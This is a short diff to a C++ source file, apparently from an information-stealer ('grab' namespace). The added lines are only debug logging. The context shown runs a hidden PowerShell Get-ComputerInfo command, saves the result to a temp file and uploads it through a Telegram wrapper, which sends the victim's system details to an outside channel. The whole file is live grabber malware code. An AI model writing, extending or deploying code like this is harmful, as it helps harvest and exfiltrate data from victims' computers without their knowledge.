@@ -1,5 +1,6 @@
 #include "../wrappers/telegramwrapper.h"
 #include "getpcinfo.h"
+#include "../debug.h"
 
 #include <iostream>
 #include <Windows.h>
@@ -14,6 +15,7 @@ namespace grab {
         fs::path tempPath = fs::temp_directory_path() / "pcinfo.txt";
 
         std::wstring command = L"powershell.exe -NoProfile -NonInteractive -Command \"Get-ComputerInfo\" > \"" + tempPath.wstring() + L"\" 2>&1";
+        Debug::Log("Getting PC Information...");
 
         STARTUPINFOW si{};
         PROCESS_INFORMATION pi{};
@@ -30,5 +32,6 @@ namespace grab {
         }
 
         Telegram::PostFile(tempPath.string());
+        Debug::Log("PC INFO: Complete");
     }
 }
